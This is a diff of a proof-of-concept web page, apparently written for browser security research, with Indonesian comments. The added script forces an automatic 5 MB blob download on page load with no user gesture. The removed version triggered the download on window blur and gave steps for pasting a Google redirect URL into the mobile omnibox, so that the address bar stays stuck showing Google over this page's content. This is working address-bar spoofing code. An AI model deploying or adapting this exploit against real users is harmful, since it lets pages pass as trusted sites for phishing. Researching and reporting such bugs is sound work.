@@ -3,131 +3,57 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - Download Freeze Chain</title>
+<title>PoC - Auto Download Freeze</title>
+<script>
+// LANGSUNG jalan saat parser ketemu script ini
+(function () {
+  try {
+    // 5 MB blob biar proses download agak lama dan UI bar sempat muncul
+    var size = 5 * 1024 * 1024;
+    var blob = new Blob(['x'.repeat(size)], { type: 'application/octet-stream' });
+    var url = URL.createObjectURL(blob);
+
+    var a = document.createElement('a');
+    a.href = url;
+    a.download = 'auto-poc.bin';
+    a.style.display = 'none';
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+
+    // Jangan revoke langsung, biar download sempat mulai
+    setTimeout(function () {
+      URL.revokeObjectURL(url);
+    }, 10000);
+
+    // Log sederhana ke console (kalau didukung)
+    console.log('[PoC] auto download triggered');
+  } catch (e) {
+    console.log('[PoC] download error: ' + e.message);
+  }
+})();
+</script>
 <style>
   body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
-  .card { background: #fff; border-radius: 12px; padding: 16px; margin-bottom: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
-  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; max-height: 220px; overflow: auto; }
-  button { width: 100%; padding: 12px; border: none; border-radius: 8px; background: #1a73e8; color: #fff; font-size: 15px; font-weight: 600; margin-top: 8px; }
-  .warn { background: #fff8e1; border-left: 4px solid #f9a825; padding: 10px; border-radius: 4px; font-size: 13px; }
-  .status { font-size: 13px; color: #555; margin-top: 8px; }
+  .card { background: #fff; border-radius: 12px; padding: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
+  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; }
 </style>
 </head>
 <body>
 
 <div class="card">
-  <h2>PoC Download Freeze</h2>
-  <div class="warn">
-    <b>Cara tes:</b><br>
-    1. Salin URL Google (<code>https://www.google.com/goto?url=...</code>).<br>
-    2. Tap omnibox, paste URL (jangan Enter).<br>
-    3. <code>blur</code> kepicu → download otomatis ke-trigger → UI download bar muncul.<br>
-    4. Tutup/keluar omnibox → cek apakah address bar nyangkut di Google sementara konten ini masih tampil.
-  </div>
-  <button id="manualBtn">Trigger Download Manual (kasih gesture)</button>
-  <button id="resetBtn">Reset</button>
-  <div class="status" id="status">Status: idle</div>
-</div>
-
-<div class="card">
-  <div class="log" id="log">[log] menunggu event...</div>
+  <h2>Auto Download Freeze PoC</h2>
+  <p>Download otomatis di-trigger dari &lt;head&gt; sebelum body dirender.</p>
+  <div class="log" id="log"></div>
 </div>
 
 <script>
-(function () {
-  const logEl = document.getElementById('log');
-  const statusEl = document.getElementById('status');
-
-  let triggered = false;
-  let blurCount = 0;
-  let downloadCount = 0;
-
-  function log(msg) {
-    const t = new Date().toLocaleTimeString();
-    logEl.textContent += `\n[${t}] ${msg}`;
-    logEl.scrollTop = logEl.scrollHeight;
-  }
-
-  function setStatus(s) {
-    statusEl.textContent = 'Status: ' + s;
-  }
-
-  // Trigger download tanpa modal, pakai blob besar biar prosesnya agak lama
-  function triggerDownload(reason) {
-    downloadCount++;
-    log('triggerDownload #' + downloadCount + ' (' + reason + ')');
-    try {
-      // 5 MB blob biar download bar / prosesnya lebih kelihatan
-      const size = 5 * 1024 * 1024;
-      const blob = new Blob(['x'.repeat(size)], { type: 'application/octet-stream' });
-      const url = URL.createObjectURL(blob);
-
-      const a = document.createElement('a');
-      a.href = url;
-      a.download = 'poc-' + downloadCount + '.bin';
-      a.style.display = 'none';
-      document.body.appendChild(a);
-      a.click();
-      a.remove();
-
-      // Jangan revoke langsung, biar download sempat mulai
-      setTimeout(() => {
-        URL.revokeObjectURL(url);
-        log('revokeObjectURL #' + downloadCount);
-      }, 10000);
-    } catch (e) {
-      log('Download error: ' + e.message);
-    }
-  }
-
-  // Event utama: blur saat user fokus ke omnibox / keluar window
-  window.addEventListener('blur', () => {
-    blurCount++;
-    log('window blur #' + blurCount);
-    if (!triggered) {
-      triggered = true;
-      setStatus('triggered');
-      // Kasih delay dikit biar omnibox sempat update URL yang di-paste
-      setTimeout(() => triggerDownload('blur'), 150);
-    }
-  });
-
-  // Fallback: visibilitychange
-  document.addEventListener('visibilitychange', () => {
-    if (document.hidden) {
-      log('visibilitychange: hidden');
-      if (!triggered) {
-        triggered = true;
-        setStatus('triggered (visibility)');
-        setTimeout(() => triggerDownload('visibility'), 150);
-      }
-    }
-  });
-
-  // Fallback: pagehide
-  window.addEventListener('pagehide', () => {
-    log('pagehide');
-  });
-
-  // Manual trigger (user gesture) buat tes apakah download jalan tanpa blur
-  document.getElementById('manualBtn').addEventListener('click', () => {
-    log('Manual button tapped');
-    triggerDownload('manual');
-  });
-
-  document.getElementById('resetBtn').addEventListener('click', () => {
-    triggered = false;
-    blurCount = 0;
-    downloadCount = 0;
-    setStatus('idle (reset)');
-    log('--- RESET ---');
-  });
-
-  log('Origin: ' + location.origin);
-  log('Href: ' + location.href);
-  log('Referrer: ' + (document.referrer || 'empty'));
-  log('Siap. Tap omnibox buat trigger blur -> download.');
-})();
+// Diagnostic setelah prompt/loop selesai
+document.getElementById('log').textContent =
+  'href: ' + location.href + '\n' +
+  'domain: ' + location.hostname + '\n' +
+  'referrer: ' + (document.referrer || 'empty') + '\n' +
+  'time: ' + new Date().toLocaleTimeString();
 </script>
 
 </body>
